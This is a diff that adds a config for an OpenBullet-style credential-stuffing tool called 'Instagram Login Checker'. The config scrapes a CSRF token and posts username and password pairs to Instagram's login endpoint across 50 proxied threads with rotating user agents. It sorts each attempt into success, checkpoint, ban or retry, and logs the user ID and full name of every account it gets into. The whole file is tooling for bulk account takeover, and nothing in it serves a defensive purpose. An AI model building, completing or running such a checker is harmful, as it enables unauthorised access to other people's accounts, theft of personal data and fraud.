@@ -1,0 +1,113 @@
+[SETTINGS]
+Name=Instagram Login Checker
+Author=OpenBullet Community
+Version=1.0
+Threads=50
+Timeout=20
+ProxyType=HTTP
+FollowRedirects=true
+UserAgentRotation=true
+MaxRetries=3
+
+[REQUESTS]
+# Get initial page for CSRF token
+GET https://www.instagram.com/ -> csrf_page
+    User-Agent: {useragent}
+    Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+    Accept-Language: en-US,en;q=0.5
+    Accept-Encoding: gzip, deflate, br
+    Connection: keep-alive
+    Upgrade-Insecure-Requests: 1
+
+# Login attempt with CSRF protection
+POST https://www.instagram.com/accounts/login/ajax/ -> login_response
+    Content-Type: application/x-www-form-urlencoded
+    X-CSRFToken: {csrf_token}
+    X-Instagram-AJAX: 1
+    X-IG-App-ID: 936619743392459
+    X-IG-WWW-Claim: hmac.AR0Pl...
+    User-Agent: {useragent}
+    Accept: */*
+    Accept-Language: en-US,en;q=0.9
+    Accept-Encoding: gzip, deflate, br
+    X-Requested-With: XMLHttpRequest
+    Origin: https://www.instagram.com
+    Connection: keep-alive
+    Referer: https://www.instagram.com/
+    BODY: enc_password=#pwd={password}:{timestamp}&username={username}
+
+[PARSE]
+# Extract CSRF token from initial page
+csrf_page -> csrf_token = /csrf_token[\"\\s]*:[\\s\"]*([^\"',\\s}]+)/
+
+# Parse login response
+login_response -> authenticated = /"authenticated"\\s*:\\s*(true|false)/
+login_response -> user_id = /"userId"\\s*:\\s*"([^"]+)"/
+login_response -> full_name = /"full_name"\\s*:\\s*"([^"]+)"/
+login_response -> error_message = /"message"\\s*:\\s*"([^"]+)"/
+
+[CHECK]
+# Success conditions
+SUCCESS: authenticated == "true"
+
+# Failure conditions
+FAIL: authenticated == "false"
+FAIL: error_message CONTAINS "incorrect"
+FAIL: error_message CONTAINS "doesn't belong"
+
+# Special cases
+CUSTOM: login_response CONTAINS "checkpoint_required" -> checkpoint
+BAN: login_response CONTAINS "rate_limit"
+BAN: login_response CONTAINS "Please wait"
+RETRY: login_response STATUS 429
+RETRY: login_response STATUS 500
+
+[LOGIC]
+# Main validation logic
+IF csrf_token NOT EXISTS
+    LOG "Failed to extract CSRF token"
+    SET_RESULT FAIL
+    EXIT
+END
+
+LOG "CSRF token extracted: " + csrf_token
+
+# Enhanced response analysis
+IF authenticated == "true"
+    LOG "Login successful for " + username
+    LOG "User ID: " + user_id
+    LOG "Full Name: " + full_name
+    SET_RESULT SUCCESS
+ELSE IF login_response CONTAINS "checkpoint_required"
+    LOG "Checkpoint required for " + username
+    SET_RESULT CUSTOM checkpoint
+ELSE IF login_response CONTAINS "rate_limit"
+    LOG "Rate limit hit"
+    SET_RESULT BAN
+ELSE IF error_message CONTAINS "password"
+    LOG "Invalid password for " + username
+    SET_RESULT FAIL
+ELSE IF error_message CONTAINS "username"
+    LOG "Invalid username: " + username
+    SET_RESULT FAIL
+ELSE
+    LOG "Unknown response for " + username
+    LOG "Error: " + error_message
+    SET_RESULT FAIL
+END
+
+[FUNCTIONS]
+# Custom validation function
+VALIDATE_RESPONSE(response)
+    IF response CONTAINS "authenticated"
+        RETURN "valid"
+    ELSE
+        RETURN "invalid"
+    END
+END
+
+# Password encryption helper
+ENCRYPT_INSTAGRAM_PASSWORD(password, timestamp)
+    # Simplified encryption - real implementation would use proper hashing
+    RETURN "#pwd=" + password + ":" + timestamp
+END
